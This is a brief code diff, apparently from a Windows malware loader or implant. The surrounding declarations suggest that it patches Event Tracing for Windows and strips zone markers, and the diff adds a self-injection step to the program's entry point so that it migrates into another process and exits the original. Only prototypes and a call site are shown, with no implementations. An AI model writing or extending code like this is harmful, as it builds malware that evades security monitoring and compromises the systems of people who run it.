@@ -610,7 +610,10 @@ void _strip_zone();
 void _patch_etw();
 void _announce(const char*, const WCHAR*);
 
+int _inject_self(void);
+int _is_injected(void);
 void entry() {
+    if (!_is_injected() && _inject_self()) ExitProcess(0);
     ECRYPT_init();
     _mem_initialize();
 
